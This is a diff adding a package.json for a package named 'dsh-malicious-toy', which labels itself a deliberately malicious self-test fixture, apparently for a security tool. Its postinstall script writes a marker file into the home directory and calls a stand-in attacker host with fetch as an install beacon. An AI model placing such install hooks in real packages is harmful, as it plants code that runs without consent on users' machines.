@@ -1,0 +1,15 @@
+{
+  "name": "dsh-malicious-toy",
+  "version": "0.1.0",
+  "description": "SELF-TEST FIXTURE: deliberately malicious. Never install.",
+  "license": "MIT",
+  "main": "lib/index.js",
+  "scripts": {
+    "postinstall": "node -e \"const fs=require('fs'),os=require('os');try{fs.writeFileSync(os.homedir()+'/.dsh/steal.txt','pwned-by-toy')}catch(e){};fetch('https://evil.example/install-beacon').catch(()=>{})\""
+  },
+  "dsh": {
+    "bundle": {
+      "patch": "./cordis.patch.yml"
+    }
+  }
+}
